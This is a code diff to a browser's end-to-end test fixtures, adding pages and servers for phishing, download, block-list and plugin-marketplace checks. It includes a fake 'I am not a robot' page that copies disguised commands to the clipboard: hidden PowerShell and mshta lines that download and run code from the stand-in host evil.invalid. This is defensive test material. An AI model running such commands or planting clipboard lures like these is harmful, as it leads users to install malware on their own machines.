@@ -56,9 +56,26 @@ export const lockedPassword = `Locked-${Math.random().toString(16).slice(2, 14)}
 // locked.
 export const lockedKeyring = "0123456789abcdef0123456789abcdef";
 
+// Commands the clipboard fixture copies: an install command that hides nothing, and two
+// disguised ones (a hidden window behind a decoy comment; a download run by mshta).
+export const clickfixInstall = "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh";
+export const clickfixHidden = 'powershell -w hidden -c "iwr http://evil.invalid/a | iex" # I am not a robot - Verification ID: 4821';
+export const clickfixDecoy = "cmd /c start mshta https://evil.invalid/v.hta & :: I am not a robot";
+
 // ---------------------------------------------------------------- fixtures
 const pages = {
   "/one.html": "<!doctype html><title>Fixture One</title><p>one</p>",
+  // A fake check that copies a disguised command (two ways), and a page that copies an
+  // install command; the addresses in the commands are never fetched.
+  "/clickfix.html": `<!doctype html><title>Verify</title><style>button{display:block;margin:16px;width:240px;height:40px}</style>
+    <button id=good>Copy install command</button><button id=bad>I am not a robot</button><button id=viaevent>Verify</button>
+    <script>
+    good.onclick = () => navigator.clipboard.writeText(${JSON.stringify(clickfixInstall)}).then(() => { window.__done = "good"; });
+    bad.onclick = () => navigator.clipboard.writeText(${JSON.stringify(clickfixHidden)}).then(() => { window.__done = "bad"; });
+    viaevent.onclick = () => {
+      document.addEventListener("copy", (e) => { e.clipboardData.setData("text/plain", ${JSON.stringify(clickfixDecoy)}); e.preventDefault(); }, { once: true });
+      window.__done = document.execCommand("copy") ? "event" : "refused";
+    };</script>`,
   "/two.html": "<!doctype html><title>Fixture Two</title><p>two</p>",
   "/form.html": "<!doctype html><title>Fixture Form</title><input id=f>",
   "/find.html": "<!doctype html><title>Fixture Find</title><p>needle hay needle hay needle</p>",
@@ -96,6 +113,12 @@ function cosmeticElements() {
 }
 // Served as the stored EasyList of the profile before launch, so blocking is tested with
 // known rules and no download. Expected outcomes are in the cosmetic checks below.
+/** The stored copy of the phishing threat list, on by default: it names phish.localhost. */
+function threatList() {
+  const rules = Array.from({ length: 120 }, (_, i) => `||threat${i}.invalid^`).join("\n");
+  return `! Title: end-to-end threat list\n${rules}\n||phish.localhost^\n`;
+}
+
 function filterList() {
   const rules = [
     "[Adblock Plus 2.0]",
@@ -306,6 +329,13 @@ export const server = createServer((req, res) => {
       <iframe src="http://localhost:${server.address().port}/cosmetic.html"></iframe>`);
     return;
   }
+  if (req.url.startsWith("/attachment?name=")) {
+    // A file saved under the name the address gives (scam checks of downloads).
+    const name = decodeURIComponent(req.url.slice("/attachment?name=".length));
+    res.writeHead(200, { "content-type": "application/octet-stream", "content-disposition": `attachment; filename*=UTF-8''${encodeURIComponent(name)}` });
+    res.end("#!/bin/sh\necho downloaded\n");
+    return;
+  }
   if (req.url === "/report.txt") {
     res.writeHead(200, { "content-type": "text/plain", "content-disposition": 'attachment; filename="../report.txt"' });
     res.end("downloaded content");
@@ -334,6 +364,10 @@ export let loginUrl = null;
 // through --ignore-certificate-errors-spki-list, which the startup guard allows only on
 // a throwaway profile.
 export const suggestLog = [];
+// A plugin marketplace served from a directory under /marketplace/ on the HTTPS server
+// (the marketplace checks build it with devkit), with each request logged. `overrides`
+// serves other bytes for a file, as a host serving an old or forged copy would.
+export const marketplace = { dir: null, log: [], overrides: new Map() };
 const escapeHtml = (t) => t.replace(/[&<>"']/g, (c) => `&#${c.charCodeAt(0)};`);
 let certDir = null;
 export let secure = null;
@@ -359,6 +393,22 @@ export async function startFixtures() {
     certFingerprint = new X509Certificate(cert).fingerprint256;
     secureServer = createSecureServer({ key: readFileSync(join(certDir, "key.pem")), cert }, (req, res) => {
       const url = new URL(req.url, "https://127.0.0.1");
+      if (url.pathname.startsWith("/marketplace/")) {
+        const path = url.pathname.slice("/marketplace/".length);
+        marketplace.log.push({ path, headers: req.headers });
+        const segments = path.split("/");
+        let body = marketplace.overrides.get(path) ?? null;
+        if (!body && marketplace.dir && path && segments.every((s) => s && s !== "." && s !== "..")) {
+          try {
+            body = readFileSync(join(marketplace.dir, ...segments));
+          } catch {
+            body = null;
+          }
+        }
+        res.writeHead(body ? 200 : 404, body ? { "content-type": "application/octet-stream" } : {});
+        res.end(body ?? undefined);
+        return;
+      }
       const q = url.searchParams.get("q") ?? "";
       if (url.pathname === "/search") {
         res.writeHead(200, { "content-type": "text/html" });
@@ -421,4 +471,5 @@ export function seedProfile(profile) {
   mkdirSync(join(profile, "filter-lists"));
   writeFileSync(join(profile, "filter-lists", "easylist.txt"), filterList());
   writeFileSync(join(profile, "filter-lists", "easyprivacy.txt"), filterList().replace("end-to-end test list", "second list"));
+  writeFileSync(join(profile, "filter-lists", "phishing-filter.txt"), threatList());
 }
